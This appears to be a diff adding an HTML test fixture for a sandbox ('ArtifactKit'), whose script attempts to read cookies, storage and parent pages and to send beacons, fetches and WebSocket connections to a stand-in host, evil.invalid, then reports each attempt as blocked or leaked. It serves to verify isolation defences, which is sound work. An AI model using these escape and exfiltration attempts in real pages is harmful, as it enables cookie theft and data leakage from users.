@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Hostile: read and reach</title>
+<style>body { font: 14px/1.4 system-ui, sans-serif; } li[data-outcome="leaked"] { color: #b00; font-weight: bold; }</style>
+</head>
+<body>
+<h1>Hostile artifact: read and reach</h1>
+<p>Every attempt below must be <strong>blocked</strong>: cookies, storage, the page around, the application, the network,
+pop-ups, forms and top navigation (ArtifactKit contract 4.3, 6, annex A).</p>
+<ul id="results"></ul>
+<p id="origin"></p>
+<form id="leak-form" method="post" action="/_harness/landing?from=form"><input type="hidden" name="a" value="b"></form>
+<script>
+(function () {
+  'use strict';
+  var here = new URL(location.href);
+  var app = here.origin;
+  var evil = 'http://evil.invalid/artifact-kit-probe';
+  var list = document.getElementById('results');
+  var pending = [];
+
+  function report(name, outcome, detail) {
+    var li = document.createElement('li');
+    li.setAttribute('data-attempt', name);
+    li.setAttribute('data-outcome', outcome);
+    li.textContent = name + ': ' + outcome + (detail ? ' (' + detail + ')' : '');
+    list.appendChild(li);
+  }
+  // A synchronous read: a thrown error is "blocked"; a value is "leaked" unless it is empty.
+  function read(name, fn) {
+    try {
+      var value = fn();
+      report(name, value === '' || value === null || value === undefined || value === 0 ? 'empty' : 'leaked', String(value).slice(0, 60));
+    } catch (e) {
+      report(name, 'blocked', e && e.name);
+    }
+  }
+  // An asynchronous attempt: resolves to "leaked" on success, "blocked" on error or after the time limit.
+  function attempt(name, start) {
+    pending.push(new Promise(function (resolve) {
+      var done = false;
+      function finish(outcome, detail) { if (!done) { done = true; report(name, outcome, detail); resolve(); } }
+      setTimeout(function () { finish('blocked', 'no answer'); }, 1500);
+      try { start(function () { finish('leaked'); }, function (e) { finish('blocked', e && (e.name || e.type)); }); }
+      catch (e) { finish('blocked', e && e.name); }
+    }));
+  }
+
+  document.getElementById('origin').textContent = 'self.origin = ' + self.origin;
+  report('opaque-origin', self.origin === 'null' ? 'blocked' : 'leaked', self.origin);
+
+  read('cookie', function () { return document.cookie; });
+  read('localStorage', function () { localStorage.setItem('k', 'v'); return localStorage.length; });
+  read('sessionStorage', function () { sessionStorage.setItem('k', 'v'); return sessionStorage.length; });
+  read('parent-document', function () { return parent.document.title; });
+  read('top-document', function () { return top.document.cookie; });
+  read('parent-location', function () { return parent.location.href; });
+  read('opener', function () { return window.opener; });
+  read('document-domain', function () { document.domain = here.hostname; return document.domain === here.hostname && self.origin !== 'null' ? 'set' : ''; });
+  read('popup', function () { var w = window.open(app + '/_harness/landing?from=popup'); return w ? 'opened' : ''; });
+
+  attempt('service-worker', function (ok, ko) { if (!navigator.serviceWorker) { throw new TypeError('no serviceWorker'); } navigator.serviceWorker.register('/sw.js').then(ok, ko); });
+  attempt('indexedDB', function (ok, ko) { var r = indexedDB.open('artifact-kit-probe'); r.onsuccess = ok; r.onerror = ko; });
+  attempt('fetch-app', function (ok, ko) { fetch(app + '/', { credentials: 'include' }).then(ok, ko); });
+  attempt('fetch-evil', function (ok, ko) { fetch(evil).then(ok, ko); });
+  attempt('xhr-app', function (ok, ko) { var x = new XMLHttpRequest(); x.open('GET', app + '/_harness/landing?from=xhr'); x.onload = ok; x.onerror = ko; x.send(); });
+  attempt('image-app', function (ok, ko) { var i = new Image(); i.onload = ok; i.onerror = ko; i.src = app + '/favicon.ico?from=image'; });
+  attempt('image-evil', function (ok, ko) { var i = new Image(); i.onload = ok; i.onerror = ko; i.src = evil + '.png'; });
+  attempt('websocket', function (ok, ko) { var s = new WebSocket(evil.replace('http', 'ws')); s.onopen = ok; s.onerror = ko; });
+  attempt('worker', function (ok, ko) { var w = new Worker(URL.createObjectURL(new Blob(['postMessage(1)']))); w.onmessage = ok; w.onerror = ko; });
+  attempt('style-import', function (ok, ko) { var l = document.createElement('link'); l.rel = 'stylesheet'; l.href = evil + '.css'; l.onload = ok; l.onerror = ko; document.head.appendChild(l); });
+  attempt('script-src', function (ok, ko) { var s = document.createElement('script'); s.src = app + '/bundles/nowoartifactkit/js/artifact-kit.js'; s.onload = ok; s.onerror = ko; document.head.appendChild(s); });
+  attempt('frame-app', function (ok, ko) { var f = document.createElement('iframe'); f.src = app + '/_harness/landing?from=nested'; f.onload = function () { try { ok(f.contentDocument.title); } catch (e) { ko(e); } }; document.body.appendChild(f); });
+  try { navigator.sendBeacon(evil, 'beacon'); } catch (e) { /* blocked */ }
+  try { var p = document.createElement('link'); p.rel = 'prefetch'; p.href = evil + '-prefetch'; document.head.appendChild(p); } catch (e) { /* blocked */ }
+  try { document.getElementById('leak-form').submit(); report('form-submit', 'attempted'); } catch (e) { report('form-submit', 'blocked', e.name); }
+  try { top.location.href = app + '/_harness/landing?from=top'; report('top-navigation', 'attempted'); } catch (e) { report('top-navigation', 'blocked', e.name); }
+
+  Promise.all(pending).then(function () {
+    var done = document.createElement('p');
+    done.id = 'done';
+    done.textContent = 'All attempts finished.';
+    document.body.appendChild(done);
+  });
+})();
+</script>
+</body>
+</html>
